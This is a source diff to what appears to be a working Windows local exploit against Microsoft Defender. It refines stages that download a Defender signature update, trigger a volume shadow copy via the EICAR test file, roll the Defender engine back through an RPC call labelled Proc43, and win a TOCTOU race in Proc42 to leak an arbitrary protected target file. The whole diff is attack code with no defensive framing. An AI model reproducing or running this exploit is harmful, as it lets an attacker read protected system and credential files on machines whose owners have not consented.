@@ -129,7 +129,13 @@ int main(int argc, char* argv[])
             // Convert narrow to wide
             static WCHAR wszTarget[MAX_PATH];
             MultiByteToWideChar(CP_ACP, 0, argv[++i], -1, wszTarget, MAX_PATH);
-            wszTargetFile = wszTarget;
+            // Strip leading drive letter (e.g. "C:") if present — the target
+            // must be NT-relative since we concat it to a \Device\... prefix.
+            WCHAR* p = wszTarget;
+            if (((p[0] >= L'a' && p[0] <= L'z') || (p[0] >= L'A' && p[0] <= L'Z')) && p[1] == L':') {
+                p += 2;
+            }
+            wszTargetFile = p;
         }
     }
 
@@ -151,25 +157,24 @@ int main(int argc, char* argv[])
 
     printf("[*] Stage 1: Download Defender Signature Update\n"); fflush(stdout);
 
-    PBYTE pPayload = NULL;
-    DWORD cbPayload = 0;
+    CAB_FILE* pFiles = NULL;
 
-    if (!DownloadDefenderUpdate(&pPayload, &cbPayload)) {
+    if (!DownloadDefenderUpdate(&pFiles)) {
         LOG_ERR("Stage 1 failed: could not download update");
         DoCleanup(&cleanup);
         return 1;
     }
 
     // Stage update files into temp directory
-    if (!PrepareUpdateDirectory(pPayload, cbPayload, cleanup.wszUpdateDir)) {
+    if (!PrepareUpdateDirectory(pFiles, cleanup.wszUpdateDir)) {
         LOG_ERR("Stage 1 failed: could not prepare update directory");
-        HeapFree(GetProcessHeap(), 0, pPayload);
+        FreeCabFiles(pFiles);
         DoCleanup(&cleanup);
         return 1;
     }
 
-    HeapFree(GetProcessHeap(), 0, pPayload);
-    pPayload = NULL;
+    FreeCabFiles(pFiles);
+    pFiles = NULL;
 
     // =====================================================================
     // Stage 2: Trigger VSS snapshot via EICAR
@@ -212,6 +217,15 @@ int main(int argc, char* argv[])
     // =====================================================================
 
     LOG_INFO("=== Stage 4: TOCTOU Race ===");
+
+    // Roll Defender back so our staged update package is a valid delta.
+    // Without this, Proc42 returns ERROR_RESOURCE_NAME_NOT_FOUND because
+    // the downloaded fwlink update doesn't match the currently installed
+    // engine version.
+    LOG_INFO("Rolling Defender engine back via Proc43...");
+    if (!RollbackDefenderEngine()) {
+        LOG_WARN("Rollback failed — continuing anyway, race may still fail at Proc42");
+    }
 
     WCHAR wszLeakedFile[MAX_PATH];
     if (!ExecuteRace(cleanup.wszUpdateDir, wszVSSDevice, wszTargetFile, wszLeakedFile)) {
